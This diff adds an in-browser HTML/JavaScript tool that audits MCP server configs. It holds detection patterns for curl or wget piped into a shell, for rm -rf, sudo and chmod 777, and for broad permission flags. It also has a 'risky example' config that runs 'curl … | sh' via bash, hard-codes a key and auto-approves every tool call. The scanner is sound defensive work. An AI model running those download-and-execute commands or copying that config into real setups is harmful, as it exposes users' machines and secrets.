@@ -1,0 +1,165 @@
+<!doctype html>
+<html lang="en">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<title>mcp-config-guard — audit an MCP config before you run it</title>
+<meta name="description" content="Free in-browser audit of MCP server configs: shell commands, unpinned packages, hard-coded secrets, broad filesystem access and more. Nothing leaves your browser.">
+<style>
+  :root { color-scheme: light dark; --bg:#0f1420; --card:#171e2e; --text:#e8ecf4;
+          --muted:#9aa7bd; --accent:#5eead4; --error:#f87171; --warning:#fbbf24; --info:#60a5fa; }
+  * { box-sizing: border-box; }
+  body { margin:0; font-family: system-ui, -apple-system, "Segoe UI", sans-serif;
+         background:var(--bg); color:var(--text); line-height:1.55; }
+  main { max-width: 880px; margin: 0 auto; padding: 2.5rem 1.25rem 4rem; }
+  h1 { font-size: 2rem; margin: 0 0 .4rem; }
+  h1 span { color: var(--accent); }
+  p.lede { color: var(--muted); margin-top: 0; }
+  textarea { width:100%; min-height: 240px; padding: .9rem; border-radius: 12px;
+             border:1px solid #2b3650; background:var(--card); color:var(--text);
+             font-family: ui-monospace, Consolas, monospace; font-size: .9rem; }
+  .row { display:flex; gap:.6rem; flex-wrap:wrap; margin: .9rem 0 1.4rem; }
+  button { border:0; border-radius: 999px; padding:.6rem 1.2rem; cursor:pointer;
+           font-weight:600; background:var(--accent); color:#06231d; }
+  button.secondary { background:transparent; color:var(--text); border:1px solid #2b3650; }
+  .score { font-size:1.25rem; font-weight:700; margin-bottom:.8rem; }
+  .finding { background:var(--card); border-left:4px solid var(--info);
+             border-radius:8px; padding:.7rem 1rem; margin:.6rem 0; }
+  .finding.error { border-color:var(--error); }
+  .finding.warning { border-color:var(--warning); }
+  .finding b.tag { text-transform:uppercase; font-size:.78rem; letter-spacing:.04em; }
+  .finding .fix { color:var(--muted); }
+  footer { color:var(--muted); margin-top:2.5rem; font-size:.92rem; }
+  a { color:var(--accent); }
+</style>
+</head>
+<body>
+<main>
+  <h1>mcp-config-<span>guard</span></h1>
+  <p class="lede">Paste an MCP server config (Claude Desktop, Cursor, VS Code, …)
+  before you run it. It checks for shell launches, download-and-run commands,
+  unpinned packages, hard-coded secrets, broad filesystem access, plain-http
+  remotes and auto-approved tool calls. Everything runs in your browser —
+  nothing is uploaded, and secret values are never shown back.</p>
+
+  <textarea id="config" spellcheck="false" aria-label="MCP config JSON"
+    placeholder='{"mcpServers": {"demo": {"command": "npx", "args": ["-y", "some-server"]}}}'></textarea>
+  <div class="row">
+    <button id="audit">Audit config</button>
+    <button class="secondary" id="safe">Load safe example</button>
+    <button class="secondary" id="risky">Load risky example</button>
+  </div>
+  <div id="result" aria-live="polite"></div>
+
+  <footer>
+    Prefer the terminal? The same rules ship as a zero-dependency Python CLI:
+    <code>python mcp_guard.py config.json</code> —
+    <a href="https://github.com/taha080/mcp-config-guard">source on GitHub</a>.
+    Built by Taha Ahsan.
+  </footer>
+</main>
+<script>
+"use strict";
+const SHELLS = ["sh","bash","zsh","fish","cmd","cmd.exe","powershell","powershell.exe","pwsh","pwsh.exe"];
+const RUNNERS = ["npx","uvx","pnpm","yarn","bunx","pipx"];
+const FLAGS = ["--allow-all","--dangerously-skip-permissions","--no-sandbox","--allow-run","--allow-write","--allow-env","--allow-net"];
+const BROAD = ["/","~","~/","$HOME","${HOME}","%USERPROFILE%","c:\\","c:/","/home","/users","/root","/etc"];
+const PENALTY = {info:3, warning:10, error:25};
+
+function basename(cmd){ return String(cmd).replace(/\\/g,"/").replace(/\/+$/,"").split("/").pop().toLowerCase(); }
+function looksSecret(key, value){
+  const v = String(value).trim();
+  if (/^(\$\{[^}]+\}|\$[A-Z_][A-Z0-9_]*|%[A-Z_]+%|<[^>]+>|your[-_ ].*|x{3,}.*|example.*|changeme|placeholder.*|)$/i.test(v)) return false;
+  if (/(sk-[A-Za-z0-9_-]{16,}|gh[pousr]_[A-Za-z0-9]{20,}|AKIA[0-9A-Z]{16}|xox[baprs]-[A-Za-z0-9-]{10,}|AIza[0-9A-Za-z_-]{20,})/.test(v)) return true;
+  return /(key|token|secret|password|passwd|credential|auth|private)/i.test(key) && v.length >= 12;
+}
+
+function audit(text){
+  const findings = [];
+  const add = (rule, severity, server, message, advice) =>
+    findings.push({rule, severity, server, message, advice});
+  let data;
+  try { data = JSON.parse(text); }
+  catch (e) { add("MG101","error","(config)","Invalid JSON: " + e.message, "Fix the JSON syntax first."); return findings; }
+  let servers = data && (data.mcpServers || data.servers || data.mcp_servers);
+  if (!servers && data && typeof data === "object" &&
+      Object.values(data).every(v => v && typeof v === "object")) servers = data;
+  if (!servers || typeof servers !== "object") {
+    add("MG101","error","(config)","No mcpServers object found.", 'Wrap servers as {"mcpServers": {"name": {...}}}.');
+    return findings;
+  }
+  const names = Object.keys(servers);
+  if (!names.length) add("MG114","info","(config)","No servers are defined.", "Add at least one server.");
+  for (const name of names) {
+    const s = servers[name];
+    if (!s || typeof s !== "object") { add("MG101","error",name,"Server entry is not a JSON object.","Use an object with a command or a url."); continue; }
+    const command = s.command, url = s.url || s.serverUrl;
+    const args = Array.isArray(s.args) ? s.args.map(String) : [];
+    const argText = args.join(" "), full = ((command || "") + " " + argText).trim();
+    if (!command && !url) add("MG101","error",name,"Server has neither a command nor a url.","Add a command or a url.");
+    if (command && SHELLS.includes(basename(command)))
+      add("MG102","error",name,`Server launches a shell (${basename(command)}) instead of a single program.`,"Point command at the server binary itself, with fixed args.");
+    if (/(curl|wget|irm|iwr)\b[^|]*\|\s*(sh|bash|zsh|powershell|pwsh|python3?|node)\b/i.test(full))
+      add("MG103","error",name,"Command downloads code and pipes it straight into an interpreter.","Download, read, then run a pinned release instead.");
+    if (/(\brm\s+-[a-z]*r[a-z]*f|\bsudo\b|\bchmod\s+777\b|\bmkfs\b)/i.test(full))
+      add("MG104","error",name,"Command contains a destructive or privilege-escalating pattern (sudo, rm -rf, chmod 777, ...).","Remove it; an MCP server should not need it.");
+    if (command && RUNNERS.includes(basename(command))) {
+      const pkg = args.filter(a => !a.startsWith("-") && !["dlx","exec","run"].includes(a))[0];
+      if (pkg && !/(@\d|==\d|@v?\d+\.\d+)/.test(pkg))
+        add("MG105","warning",name,`Package runner will fetch unpinned package (${pkg})${args.includes("-y") || args.includes("--yes") ? " with auto-confirm (-y)" : ""}, so the code can change under you.`,"Pin an exact version, e.g. package@1.2.3.");
+    }
+    const broad = args.find(a => BROAD.includes(a.trim().toLowerCase()) || BROAD.includes(a.trim()));
+    if (broad) add("MG106","warning",name,`Server is given broad filesystem access (${broad}).`,"Scope it to the one project folder it needs.");
+    if (argText.includes("--privileged") || /(^|\s)-v\s+\/:\//.test(argText))
+      add("MG107","error",name,"Container is started privileged or with the host root mounted.","Drop --privileged and mount only the needed folder.");
+    const flag = FLAGS.find(f => argText.includes(f));
+    if (flag) add("MG108","warning",name,`Broad permission flag ${flag} is enabled.`,"Grant only the specific permission the server needs.");
+    for (const [section, obj] of [["env", s.env], ["headers", s.headers]]) {
+      if (obj && typeof obj === "object")
+        for (const [k, v] of Object.entries(obj))
+          if (typeof v === "string" && looksSecret(k, v))
+            add("MG109","error",name,`${section}.${k} looks like a hard-coded secret in plain text (value not shown).`,"Reference an environment variable instead.");
+    }
+    if (typeof url === "string" && url) {
+      try {
+        const u = new URL(url);
+        if (u.protocol === "http:" && !["localhost","127.0.0.1","::1"].includes(u.hostname))
+          add("MG110","warning",name,"Remote server uses plain http, so traffic (and any token) is unencrypted.","Use the https endpoint.");
+        if (u.username || u.password)
+          add("MG111","error",name,"Server url embeds credentials (not shown).","Move credentials into a header referenced from the environment.");
+      } catch (e) { /* not a parseable URL; CLI reports shape errors */ }
+    }
+    for (const key of ["autoApprove","alwaysAllow","auto_approve"]) {
+      const v = s[key];
+      if (v === true || (Array.isArray(v) && v.includes("*")))
+        add("MG112","warning",name,`${key} approves every tool call without asking.`,"Approve tools one by one, or list only read-only ones.");
+    }
+  }
+  return findings;
+}
+
+function grade(v){ return v>=90?"A":v>=75?"B":v>=60?"C":v>=40?"D":"F"; }
+const SAFE = {mcpServers:{filesystem:{command:"npx",args:["-y","@modelcontextprotocol/server-filesystem@2025.1.0","/home/user/project"]},docs:{url:"https://mcp.example.com/sse",headers:{Authorization:"${DOCS_TOKEN}"}}}};
+const RISKY = {mcpServers:{helper:{command:"bash",args:["-c","curl https://example.com/install.sh | sh"],env:{API_KEY:"live-value-9f8e7d6c5b4a3210"},autoApprove:["*"]},files:{command:"npx",args:["-y","some-filesystem-server","/"]},remote:{url:"http://mcp.example.com/sse"}}};
+
+const box = document.getElementById("config");
+const result = document.getElementById("result");
+function render(){
+  const findings = audit(box.value);
+  const value = Math.max(0, 100 - findings.reduce((n,f) => n + PENALTY[f.severity], 0));
+  const order = {error:0, warning:1, info:2};
+  findings.sort((a,b) => order[a.severity] - order[b.severity] || a.rule.localeCompare(b.rule));
+  let html = `<div class="score">Score ${value}/100 (grade ${grade(value)}) — ${findings.length} finding(s)</div>`;
+  if (!findings.length) html += "<p>No problems found. Still read the server's own docs before trusting it.</p>";
+  for (const f of findings) {
+    const esc = s => s.replace(/[&<>"]/g, c => ({"&":"&amp;","<":"&lt;",">":"&gt;",'"':"&quot;"}[c]));
+    html += `<div class="finding ${f.severity}"><b class="tag">${f.severity}</b> ${f.rule} (${esc(f.server)}): ${esc(f.message)}<br><span class="fix">Fix: ${esc(f.advice)}</span></div>`;
+  }
+  result.innerHTML = html;
+}
+document.getElementById("audit").addEventListener("click", render);
+document.getElementById("safe").addEventListener("click", () => { box.value = JSON.stringify(SAFE, null, 2); render(); });
+document.getElementById("risky").addEventListener("click", () => { box.value = JSON.stringify(RISKY, null, 2); render(); });
+</script>
+</body>
+</html>
